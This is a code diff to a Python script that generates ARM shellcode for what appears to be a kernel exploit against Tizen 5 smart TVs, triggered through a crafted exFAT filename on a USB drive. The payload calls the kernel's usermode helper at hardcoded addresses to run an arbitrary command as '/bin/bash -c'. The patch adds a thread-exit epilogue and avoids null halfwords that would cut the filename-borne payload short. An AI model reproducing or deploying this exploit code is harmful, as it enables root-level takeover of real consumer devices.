@@ -36,6 +36,10 @@ PROFILES = {
         "coherent": 0xC001CEE8,
         "umh": 0xC003A2E4,
         "park": 0xC051EDCC,
+        # Exit the trigger thread after UMH instead of parking it. A parked
+        # exFAT readdir thread keeps the USB mount busy and can block standby
+        # on Tizen 5; see issue #7.
+        "exit": 0xC0028AB8,
         "uep": 0xC01D49B8,
         "path": "/bin/bash",
         # Physical-TV observation: sda2 mounts exactly here. p1 may fire
@@ -72,6 +76,24 @@ def emit(profile, beacon=None):
     ldr     r3, coherent_addr
     blx     r3
 """
+    if "exit" in p:
+        # mov r0, #0 would encode a 0x0000 halfword, which terminates an exFAT
+        # name fragment mid-payload; build zero from #1 instead.
+        epilogue = """    mov     r0, #1
+    sub     r0, r0, #1
+    ldr     r4, exit_addr
+    blx     r4
+    b       .
+"""
+        epilogue_literal = f"exit_addr:     .word 0x{p['exit']:08x}\n"
+    else:
+        epilogue = """1:  movw    r0, #0xffff
+    movt    r0, #0x7fff
+    ldr     r4, park_addr
+    blx     r4
+    b       1b
+"""
+        epilogue_literal = f"park_addr:     .word 0x{p['park']:08x}\n"
     return f""".syntax unified
 .arm
 .global _start
@@ -97,11 +119,7 @@ _start:
     sub     r3, r3, #1
     ldr     r4, umh_addr
     blx     r4
-1:  movw    r0, #0xffff
-    movt    r0, #0x7fff
-    ldr     r4, park_addr
-    blx     r4
-    b       1b
+{epilogue}
 
 path:       .asciz "{p['path']}"
 arg_c:      .asciz "-c"
@@ -109,9 +127,8 @@ command:    .asciz "{p['command']}"
     .balign 4, 0x41
 coherent_addr: .word 0x{p['coherent']:08x}
 umh_addr:      .word 0x{p['umh']:08x}
-park_addr:     .word 0x{p['park']:08x}
 saved_ip_addr: .word 0xc0008d00
-""" + (f"""uep_addr:       .word 0x{p['uep']:08x}
+{epilogue_literal}""" + (f"""uep_addr:       .word 0x{p['uep']:08x}
 uep_word0:      .word 0xe3a00002
 uep_word1:      .word 0xe12fff1e
 """ if p["uep"] is not None else "")
